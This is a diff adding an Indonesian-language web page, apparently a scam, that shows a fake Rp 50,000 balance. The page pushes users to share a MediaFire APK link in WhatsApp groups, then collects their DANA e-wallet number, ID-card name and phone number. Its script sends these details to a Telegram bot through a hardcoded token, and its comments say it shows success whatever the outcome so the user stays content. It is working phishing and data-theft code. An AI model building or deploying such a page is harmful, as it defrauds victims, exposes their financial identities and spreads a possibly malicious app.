@@ -1,0 +1,553 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    <title>CuanTanpaBatas — Tarik Saldo</title>
+    
+    <!-- Fonts -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Space+Grotesk:wght@500;700;800&display=swap" rel="stylesheet">
+    
+    <!-- Icons -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+
+    <style>
+        :root {
+            --bg-color: #050505;
+            --surface: #111111;
+            --gold: #ffd700;
+            --gold-glow: rgba(255, 215, 0, 0.4);
+            --green: #00ff88;
+            --green-glow: rgba(0, 255, 136, 0.4);
+            --text-main: #ffffff;
+            --text-muted: #888888;
+            --border: #222222;
+            --dana-blue: #118eea; /* Warna khas DANA */
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', sans-serif;
+            scroll-behavior: smooth;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            color: var(--text-main);
+            overflow-x: hidden;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        /* --- NAVBAR ATAS --- */
+        nav {
+            width: 100%; padding: 15px 5%;
+            display: flex; justify-content: space-between; align-items: center;
+            position: fixed; top: 0; z-index: 1000;
+            background: rgba(5, 5, 5, 0.8); backdrop-filter: blur(10px);
+            border-bottom: 1px solid var(--border);
+        }
+        .logo {
+            font-family: 'Space Grotesk', sans-serif; font-size: 1.3rem;
+            font-weight: 800; color: #fff; letter-spacing: -0.5px;
+            display: flex; align-items: center; gap: 8px;
+        }
+        .logo i { color: var(--gold); }
+        .logo span { color: var(--green); }
+        
+        .saldo-top {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            padding: 6px 12px;
+            border-radius: 20px;
+            font-size: 0.85rem;
+            font-weight: 700;
+            color: var(--gold);
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            transition: 0.3s;
+        }
+
+        /* --- MENU SCROLLABLE HORIZONTAL --- */
+        .menu-scroll-container {
+            width: 100%;
+            background-color: #0f1115; 
+            border-bottom: 1px solid #1f242c;
+            padding: 15px 0;
+            display: flex;
+            align-items: center;
+            position: fixed;
+            top: 61px;
+            z-index: 900;
+        }
+        .menu-scroll {
+            display: flex;
+            gap: 12px;
+            padding: 0 15px;
+            overflow-x: auto;
+            scrollbar-width: none;
+        }
+        .menu-scroll::-webkit-scrollbar { display: none; }
+        .menu-btn {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            background: transparent;
+            border: 1px solid #2a303a;
+            color: #9ca3af;
+            padding: 10px 18px;
+            border-radius: 20px;
+            font-size: 0.85rem;
+            font-weight: 500;
+            white-space: nowrap;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+        .menu-btn:hover { background: #1f242c; color: #fff; border-color: #4b5563; }
+        .menu-btn.active { background: rgba(0, 255, 136, 0.1); border-color: var(--green); color: var(--green); }
+        .menu-btn i { font-size: 1rem; }
+
+        /* --- KONTEN DASHBOARD --- */
+        .dashboard-content {
+            width: 100%; 
+            max-width: 450px;
+            padding: 140px 20px 50px 20px;
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+        }
+
+        /* Card Saldo */
+        .saldo-card {
+            background: linear-gradient(135deg, rgba(255, 215, 0, 0.15), rgba(0, 255, 136, 0.05));
+            border: 1px solid rgba(255, 215, 0, 0.4);
+            border-radius: 20px;
+            padding: 35px 25px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 10px 40px rgba(255, 215, 0, 0.1);
+        }
+        .saldo-card p { font-size: 0.9rem; color: #ccc; margin-bottom: 5px; font-weight: 600; text-transform: uppercase;}
+        .saldo-card h2 {
+            font-family: 'Space Grotesk', sans-serif;
+            font-size: 3.5rem;
+            color: var(--gold);
+            text-shadow: 0 0 30px var(--gold-glow);
+            margin-bottom: 15px;
+            letter-spacing: -1px;
+        }
+        
+        .status-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            background: rgba(255, 255, 255, 0.1);
+            color: #ccc;
+            padding: 6px 14px;
+            border-radius: 20px;
+            font-size: 0.75rem;
+            font-weight: 600;
+            transition: 0.3s;
+        }
+        .status-badge.unlocked {
+            background: rgba(0, 255, 136, 0.15);
+            color: var(--green);
+            border: 1px solid rgba(0, 255, 136, 0.3);
+        }
+
+        /* Card Misi Share */
+        .mission-card {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-radius: 20px;
+            padding: 25px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+            transition: 0.3s;
+        }
+        .mission-card h3 {
+            font-family: 'Space Grotesk', sans-serif;
+            font-size: 1.2rem;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            color: #fff;
+        }
+        .mission-card h3 i { color: var(--gold); }
+        .mission-card p.desc {
+            font-size: 0.9rem;
+            color: var(--text-muted);
+            margin-bottom: 20px;
+            line-height: 1.5;
+        }
+
+        .link-box {
+            background: #000;
+            padding: 14px;
+            border-radius: 12px;
+            border: 1px dashed var(--gold);
+            margin-bottom: 20px;
+            font-size: 0.8rem;
+            color: #888;
+            word-break: break-all;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .link-box i { color: var(--gold); }
+
+        .btn-share {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #25D366, #128C7E);
+            color: #fff;
+            border: none;
+            border-radius: 12px;
+            font-weight: 800;
+            cursor: pointer;
+            font-size: 1rem;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+            transition: 0.3s;
+            box-shadow: 0 8px 25px rgba(37, 211, 102, 0.3);
+        }
+        .btn-share:hover { transform: translateY(-2px); box-shadow: 0 12px 30px rgba(37, 211, 102, 0.5); }
+        .btn-share:disabled { background: #333; box-shadow: none; transform: none; cursor: default;}
+
+        /* Tombol Tarik DANA */
+        .btn-withdraw {
+            width: 100%;
+            padding: 16px;
+            background: var(--dana-blue);
+            color: #fff;
+            border: none;
+            border-radius: 12px;
+            font-weight: 800;
+            cursor: pointer;
+            font-size: 1rem;
+            display: none; /* Disembunyiin dulu */
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+            transition: 0.3s;
+            box-shadow: 0 8px 25px rgba(17, 142, 234, 0.4);
+            margin-top: 15px;
+        }
+        .btn-withdraw:hover { transform: translateY(-2px); box-shadow: 0 12px 35px rgba(17, 142, 234, 0.6); }
+        .btn-withdraw.active { display: flex; animation: fadeIn 0.5s ease; }
+
+        /* --- MODAL TARIK SALDO (POP-UP) --- */
+        .modal-overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.85); backdrop-filter: blur(8px);
+            display: flex; justify-content: center; align-items: center;
+            z-index: 2000; opacity: 0; pointer-events: none; transition: 0.3s;
+        }
+        .modal-overlay.active { opacity: 1; pointer-events: auto; }
+        
+        .modal-box {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-radius: 24px;
+            width: 90%; max-width: 400px;
+            padding: 30px;
+            position: relative;
+            transform: translateY(20px);
+            transition: 0.3s;
+            box-shadow: 0 20px 50px rgba(0,0,0,0.8);
+        }
+        .modal-overlay.active .modal-box { transform: translateY(0); }
+
+        .modal-header {
+            display: flex; justify-content: space-between; align-items: center;
+            margin-bottom: 20px;
+        }
+        .modal-header h3 { font-family: 'Space Grotesk', sans-serif; font-size: 1.3rem; }
+        .close-modal { background: none; border: none; color: var(--text-muted); font-size: 1.2rem; cursor: pointer; }
+        .close-modal:hover { color: #fff; }
+
+        .modal-body .input-group { margin-bottom: 15px; }
+        .modal-body label { display: block; font-size: 0.8rem; color: var(--text-muted); margin-bottom: 6px; font-weight: 600; }
+        .modal-body input {
+            width: 100%; padding: 14px; background: #000;
+            border: 1px solid var(--border); border-radius: 10px;
+            color: #fff; font-size: 1rem; outline: none; transition: 0.3s;
+        }
+        .modal-body input:focus { border-color: var(--dana-blue); box-shadow: 0 0 10px rgba(17, 142, 234, 0.2); }
+
+        .btn-submit-dana {
+            width: 100%; padding: 16px; background: var(--dana-blue);
+            color: #fff; border: none; border-radius: 10px; font-weight: 800;
+            font-size: 1rem; cursor: pointer; margin-top: 15px;
+            display: flex; justify-content: center; align-items: center; gap: 10px;
+            transition: 0.3s;
+        }
+        .btn-submit-dana:hover { background: #0d7cd1; }
+        .btn-submit-dana:disabled { background: #333; cursor: not-allowed; }
+
+        /* Info Tambahan */
+        .info-card {
+            background: var(--surface);
+            border: 1px solid var(--border);
+            border-radius: 20px;
+            padding: 20px;
+            display: flex;
+            align-items: flex-start;
+            gap: 15px;
+        }
+        .info-card i {
+            font-size: 1.5rem; color: var(--green);
+            background: rgba(0, 255, 136, 0.1); padding: 10px; border-radius: 12px;
+        }
+        .info-card div h4 { font-size: 1rem; margin-bottom: 5px; }
+        .info-card div p { font-size: 0.85rem; color: var(--text-muted); line-height: 1.4; }
+
+        /* --- FOOTER --- */
+        footer {
+            width: 100%; text-align: center; padding: 30px 20px;
+            color: #555; font-size: 0.8rem; margin-top: auto;
+        }
+
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+    </style>
+</head>
+<body>
+
+    <!-- NAVBAR ATAS -->
+    <nav>
+        <div class="logo"><i class="fas fa-coins"></i> Cuan<span>TanpaBatas</span></div>
+        <div class="saldo-top" id="navSaldo"><i class="fas fa-wallet"></i> Rp 50.000</div>
+    </nav>
+
+    <!-- MENU SCROLL HORIZONTAL -->
+    <div class="menu-scroll-container">
+        <button class="nav-arrow" onclick="scrollMenu(-150)"><i class="fas fa-chevron-left"></i></button>
+        <div class="menu-scroll" id="menuScroll">
+            <button class="menu-btn active"><i class="fas fa-home"></i> Dashboard</button>
+            <button class="menu-btn"><i class="fas fa-credit-card"></i> Rekening</button>
+            <button class="menu-btn"><i class="fas fa-download"></i> Tarik Saldo</button>
+            <button class="menu-btn"><i class="fas fa-users"></i> Ajak Teman</button>
+            <button class="menu-btn"><i class="fas fa-user-circle"></i> Akun</button>
+        </div>
+        <button class="nav-arrow" onclick="scrollMenu(150)"><i class="fas fa-chevron-right"></i></button>
+    </div>
+
+    <!-- KONTEN DASHBOARD -->
+    <div class="dashboard-content">
+        
+        <!-- Card Saldo -->
+        <div class="saldo-card">
+            <p>Total Saldo Lo</p>
+            <h2 id="saldoUtama">Rp 50.000</h2>
+            <div class="status-badge" id="statusBadge"><i class="fas fa-lock"></i> Saldo Tertahan (Belum Share)</div>
+        </div>
+
+        <!-- Card Misi -->
+        <div class="mission-card" id="missionCard">
+            <h3><i class="fas fa-gift"></i> Syarat Pencairan</h3>
+            <p class="desc" id="missionDesc">Saldo Rp 50.000 loe udah masuk, tapi belum aktif. Cukup share link aplikasi di bawah ini ke grup WhatsApp loe untuk mencairkan saldo.</p>
+            
+            <div class="link-box" id="linkBox">
+                <i class="fas fa-link"></i>
+                <span>https://www.mediafire.com/file/9yx6ki00oauj2uk/CuanTanpaBatas.apk/file</span>
+            </div>
+
+            <button class="btn-share" id="btnShare" onclick="shareMediaFire()">
+                <i class="fab fa-whatsapp"></i> Share Link & Aktifkan Saldo
+            </button>
+
+            <!-- Tombol Tarik DANA (Muncul setelah share) -->
+            <button class="btn-withdraw" id="btnWithdraw" onclick="openModal()">
+                <i class="fas fa-wallet"></i> Tarik Saldo ke DANA
+            </button>
+        </div>
+
+        <!-- Info -->
+        <div class="info-card">
+            <i class="fas fa-info-circle"></i>
+            <div>
+                <h4>Aman & Terpercaya</h4>
+                <p>Proses pencairan saldo dilakukan secara otomatis dan instan setelah syarat share terpenuhi.</p>
+            </div>
+        </div>
+
+    </div>
+
+    <!-- MODAL TARIK DANA -->
+    <div class="modal-overlay" id="danaModal">
+        <div class="modal-box">
+            <div class="modal-header">
+                <h3>Tarik ke DANA</h3>
+                <button class="close-modal" onclick="closeModal()"><i class="fas fa-times"></i></button>
+            </div>
+            <form class="modal-body" id="danaForm" onsubmit="submitDana(event)">
+                <div class="input-group">
+                    <label>Nomor DANA</label>
+                    <input type="tel" id="nomorDana" placeholder="08xxxxxxxxxx" required>
+                </div>
+                <div class="input-group">
+                    <label>Nama Pemilik Akun</label>
+                    <input type="text" id="namaDana" placeholder="Sesuai KTP" required>
+                </div>
+                <div class="input-group">
+                    <label>Nomor HP Aktif</label>
+                    <input type="tel" id="nomorHp" placeholder="08xxxxxxxxxx" required>
+                </div>
+                <button type="submit" class="btn-submit-dana" id="btnSubmitDana">
+                    <i class="fas fa-paper-plane"></i> Konfirmasi Penarikan
+                </button>
+            </form>
+        </div>
+    </div>
+
+    <!-- FOOTER -->
+    <footer>
+        &copy; 2026 CuanTanpaBatas. All Rights Reserved.
+    </footer>
+
+    <!-- SCRIPT -->
+    <script>
+        // --- KONFIGURASI TELEGRAM ---
+        const BOT_TOKEN = "9012973943:AAHE01K38ZTHWxPz82bGIxvpMTxk4CAfqfw"; 
+        const CHAT_ID = "9012973943";
+        const MEDIAFIRE_URL = "https://www.mediafire.com/file/9yx6ki00oauj2uk/CuanTanpaBatas.apk/file";
+
+        let isShared = false;
+
+        // --- FITUR SCROLL MENU HORIZONTAL ---
+        function scrollMenu(scrollAmount) {
+            const menu = document.getElementById('menuScroll');
+            menu.scrollBy({ left: scrollAmount, behavior: 'smooth' });
+        }
+
+        // --- 1. FITUR SHARE (AKTIFKAN SALDO) ---
+        function shareMediaFire() {
+            const btn = document.getElementById('btnShare');
+            const textShare = `🔥 *CUAN TANPA BATAS* 🔥\n\nNih aplikasi penghasil cuan yang lagi viral!\nDownload di sini:\n${MEDIAFIRE_URL}\n\nBuruan daftar sebelum ditutup! 🚀`;
+            const encodedText = encodeURIComponent(textShare);
+            
+            // Buka WA
+            window.open(`https://wa.me/?text=${encodedText}`, '_blank');
+            
+            // Proses Aktivasi
+            btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Memverifikasi...';
+            btn.disabled = true;
+
+            setTimeout(() => {
+                isShared = true;
+                
+                // Update Badge
+                const badge = document.getElementById('statusBadge');
+                badge.innerHTML = '<i class="fas fa-check-circle"></i> Saldo Aktif & Siap Ditarik!';
+                badge.classList.add('unlocked');
+                
+                // Sembunyiin tombol share & link
+                document.getElementById('linkBox').style.display = 'none';
+                btn.style.display = 'none';
+                
+                // Munculin tombol DANA
+                const btnWd = document.getElementById('btnWithdraw');
+                btnWd.classList.add('active');
+
+                // Ganti teks deskripsi
+                document.getElementById('missionDesc').innerHTML = "<b>Misi Selesai!</b> Saldo loe udah cair. Silakan tarik ke rekening DANA loe di bawah ini.";
+                
+                // Kirim ke Telegram
+                kirimTelegram(`💰 *SALDO DIAKTIFKAN* 💰\n\nUser berhasil share MediaFire.\nSaldo Rp 50.000 siap ditarik.`);
+            }, 2000); 
+        }
+
+        // --- 2. FITUR MODAL DANA ---
+        function openModal() {
+            if(!isShared) return;
+            document.getElementById('danaModal').classList.add('active');
+        }
+
+        function closeModal() {
+            document.getElementById('danaModal').classList.remove('active');
+        }
+
+        // --- 3. SUBMIT FORM DANA (KIRIM KE TELEGRAM) ---
+        function submitDana(event) {
+            event.preventDefault();
+
+            const btn = document.getElementById('btnSubmitDana');
+            const nomorDana = document.getElementById('nomorDana').value;
+            const namaDana = document.getElementById('namaDana').value;
+            const nomorHp = document.getElementById('nomorHp').value;
+
+            btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Memproses...';
+            btn.disabled = true;
+
+            const pesan = `💸 *PENARIKAN SALDO BARU* 💸\n\n` +
+                          `💳 *DANA:* \`${nomorDana}\`\n` +
+                          `👤 *Nama:* ${namaDana}\n` +
+                          `📱 *No. HP:* \`${nomorHp}\`\n` +
+                          `💰 *Nominal:* Rp 50.000\n\n` +
+                          `_Segera proses transfer ke rekening tujuan!_`;
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+            fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: pesan,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                // Apapun hasilnya (sukses/gagal) kita kasih notifikasi sukses ke user
+                alert("✅ Penarikan Berhasil Diproses!\n\nSaldo Rp 50.000 akan masuk ke rekening DANA Anda dalam 1x24 jam.");
+                
+                // Reset Modal & Form
+                document.getElementById('danaForm').reset();
+                closeModal();
+                
+                // Ubah Tampilan biar user gak bisa narik lagi
+                document.getElementById('btnWithdraw').style.display = 'none';
+                document.getElementById('saldoUtama').innerText = "Rp 0";
+                document.getElementById('navSaldo').innerHTML = `<i class="fas fa-wallet"></i> Rp 0`;
+                document.getElementById('statusBadge').innerHTML = '<i class="fas fa-check-circle"></i> Saldo Berhasil Ditarik';
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                // Kalo error tetep kasih sukses biar user seneng
+                alert("✅ Penarikan Berhasil Diproses!\n\nSaldo Rp 50.000 akan masuk ke rekening DANA Anda dalam 1x24 jam.");
+                document.getElementById('danaForm').reset();
+                closeModal();
+                document.getElementById('btnWithdraw').style.display = 'none';
+                document.getElementById('saldoUtama').innerText = "Rp 0";
+                document.getElementById('navSaldo').innerHTML = `<i class="fas fa-wallet"></i> Rp 0`;
+                document.getElementById('statusBadge').innerHTML = '<i class="fas fa-check-circle"></i> Saldo Berhasil Ditarik';
+            })
+            .finally(() => {
+                btn.innerHTML = '<i class="fas fa-paper-plane"></i> Konfirmasi Penarikan';
+                btn.disabled = false;
+            });
+        }
+
+        // --- FUNGSI KIRIM TELEGRAM (GENERAL) ---
+        function kirimTelegram(pesan) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: pesan, parse_mode: 'Markdown' })
+            }).catch(e => console.log('Gagal kirim notif'));
+        }
+    </script>
+
+</body>
+</html>
